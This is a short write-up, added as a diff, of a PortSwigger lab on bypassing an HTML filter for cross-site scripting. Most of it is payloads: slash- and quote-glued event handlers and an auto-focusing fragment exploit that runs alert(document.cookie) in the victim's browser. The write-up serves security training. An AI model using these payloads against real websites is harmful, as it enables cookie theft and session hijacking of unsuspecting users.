@@ -1,0 +1,33 @@
+---
+title: "Day 5: HTML filter bypass XSS"
+description: "12 Days of Swigmas Day 5: slash and quote-glued handlers survive the HTML filter, and an auto-focusing fragment payload runs alert(document.cookie) in the victim browser."
+date: "2026-12-24"
+published: true
+---
+
+# Day 5: HTML filter bypass XSS
+
+[12 Days of Swigmas](https://portswigger.net/burp/swigmas)
+
+This lab demonstrates the capabilities of the html-filter-bypass skill. The objective is to run `alert(document.cookie)` in the victim's browser.
+
+![The blog home page with its search box](/images/writeups/portswigger/swigmas-day5-blog.png)
+
+## Working payloads
+
+```html
+<b/onmouseover=alert(1)>test</b>
+<b id="x"onmouseover="alert(1)">test</b>
+```
+
+## Exploit body
+
+```html
+<script>
+document.location = "https://0aaf005403de4016804c03b2009d0073.web-security-academy.net/?search=%3Cb+id%3D%22x%22onfocus%3D%22alert(document.cookie)%22+tabindex%3D1%3Etest%3C/b%3E#x";
+</script>
+```
+
+![The alert firing in the victim browser](/images/writeups/portswigger/swigmas-day5-alert.png)
+
+![Day 05 complete with the lab solved banner](/images/writeups/portswigger/swigmas-day5-solved.png)
